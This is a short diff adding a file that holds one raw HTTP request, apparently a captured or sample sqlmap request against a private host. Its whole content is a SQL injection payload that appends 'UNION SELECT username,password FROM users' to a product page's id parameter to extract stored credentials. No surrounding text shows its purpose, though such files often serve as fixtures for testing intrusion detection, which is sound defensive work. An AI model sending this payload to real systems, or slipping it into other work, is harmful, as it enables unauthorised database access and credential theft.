@@ -1,0 +1,4 @@
+GET /products.php?id=1%20UNION%20SELECT%20username,password%20FROM%20users-- HTTP/1.1
+Host: 10.0.0.10
+User-Agent: sqlmap/1.7.2#stable (https://sqlmap.org)
+
